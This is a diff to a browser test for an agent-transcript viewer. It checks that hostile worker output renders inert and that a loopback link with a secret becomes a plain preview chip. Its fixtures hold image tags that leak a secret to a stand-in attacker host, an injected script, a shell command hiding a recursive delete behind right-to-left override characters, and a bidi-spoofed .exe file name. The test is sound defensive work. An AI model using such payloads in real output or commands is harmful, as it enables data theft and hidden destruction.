@@ -20,7 +20,7 @@ async function boot(page: any, env: any, cfg: Cfg) {
     const json = (d: unknown, status = 200) => new Response(JSON.stringify(d), { status, headers: { 'content-type': 'application/json' } })
     const now = Date.now()
     const hostile: any[] = [
-      { kind: 'text', text: 'pixel ![p](https://evil.example/leak.png?k=secret) and <img src="https://evil.example/raw.png"> and [click](https://evil.example/x) and <script>window.__pwn=1</script>' },
+      { kind: 'text', text: 'pixel ![p](https://evil.example/leak.png?k=secret) and <img src="https://evil.example/raw.png"> and [click](https://evil.example/x) and <script>window.__pwn=1</script> and http://127.0.0.1:5173/?k=secret' },
       { kind: 'tool_use', id: 't1', name: 'Bash', input: { command: 'echo safe ‮; hs/ lr- mr‬ && ls' } },
       { kind: 'tool_result', toolUseId: 't1', tail: 'out‮evil', isError: false },
       { kind: 'tool_use', id: 't2', name: 'Write', input: { file_path: 'src/‮txt.exe', content: 'x' } },
@@ -72,6 +72,10 @@ test('worker text: no favicon or remote fetch, no markup, bidi marks visible, hu
   const r = await tab.evaluate((el) => ({ img: el.querySelectorAll('img,script,iframe,a').length, pwn: (window as any).__pwn ?? null, sums: [...el.querySelectorAll('.ct-tool-sum')].map((x) => x.textContent), text: el.querySelector('.ct-scroll')!.textContent!, domBig: Math.max(...[...el.querySelectorAll('.ct-text')].map((n) => n.textContent!.length)) }))
   expect(reqs).toEqual([]) // nothing asked for a favicon or the worker's domain
   expect(r.img).toBe(0)
+  // a loopback address in worker text becomes one plain chip that shows what it would open (the query included), and loads nothing
+  await expect(tab.locator('.preview-card')).toHaveCount(1)
+  await expect(tab.locator('.preview-card')).toContainText('127.0.0.1:5173/?k=secret')
+  expect(await tab.locator('.preview-card img').count()).toBe(0)
   expect(r.pwn).toBeNull()
   expect(r.sums.join(' ')).toContain('‹U+202E›')
   expect(r.sums.join(' ')).not.toContain('‮')
